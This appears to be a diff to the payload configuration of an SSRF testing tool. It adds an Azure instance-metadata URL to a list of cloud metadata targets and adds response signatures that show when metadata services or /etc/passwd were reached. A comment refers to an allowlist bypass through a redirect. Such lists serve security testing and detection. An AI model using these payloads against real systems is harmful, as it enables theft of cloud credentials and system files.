@@ -26,6 +26,7 @@ payloads:
     - "http://metadata.google.internal/computeMetadata/v1/"
     - "http://169.254.170.2/v2/metadata"           # ECS metadata
     - "http://100.100.100.200/latest/meta-data/"   # Alibaba Cloud
+    - "http://169.254.169.254/metadata/instance?api-version=2021-02-01"   # Azure IMDS
 
   redirect_chain:
     # 5-B-2 allowlist bypass via the collaborator's 302: the target's SSRF
@@ -83,3 +84,6 @@ internal_response_signatures:
   - "computeMetadata"                 # GCP
   - "TaskARN"                         # ECS
   - "root:x:0:0"                      # /etc/passwd via file:// SSRF
+  - "azEnvironment"                   # Azure IMDS
+  - "Required metadata header not specified"   # Azure IMDS reached without its header
+  - "Missing Metadata-Flavor"         # GCP metadata reached without its header
